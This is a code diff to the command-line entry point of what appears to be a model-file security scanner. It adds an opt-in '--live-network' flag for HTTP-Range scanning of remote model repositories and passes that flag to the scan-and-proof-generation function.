@@ -2844,6 +3939,7 @@ def main(argv: Sequence[str] | None = None) -> int:
         help="Policy profile (balanced, strict, malware-only).",
     )
     parser.add_argument("--budget-s", type=float, default=15.0, help="Scan budget in seconds.")
+    parser.add_argument("--live-network", action="store_true", help="Enable opt-in HTTP-Range live network scan for remote HF model repos.")
     parser.add_argument("--write-dir", help="Optional directory to write proof_trace.json and PoC verifiers.")
     parser.add_argument("--compact", action="store_true", help="Emit compact single-line JSON.")
     parser.add_argument("--self-check", action="store_true", help="Run built-in Z3 Datalog & PoC self-check.")
@@ -2857,7 +3953,7 @@ def main(argv: Sequence[str] | None = None) -> int:
     if not args.target:
         parser.error("target is required unless --self-check is specified")
 
-    res = reason_and_generate_poc(args.target, budget_s=args.budget_s, profile=args.profile)
+    res = reason_and_generate_poc(args.target, budget_s=args.budget_s, profile=args.profile, live_network=args.live_network)
     if args.write_dir:
         res["written_bundle"] = write_poc_bundle(res, args.write_dir)
     print(json.dumps(res, indent=None if args.compact else 2, sort_keys=True))
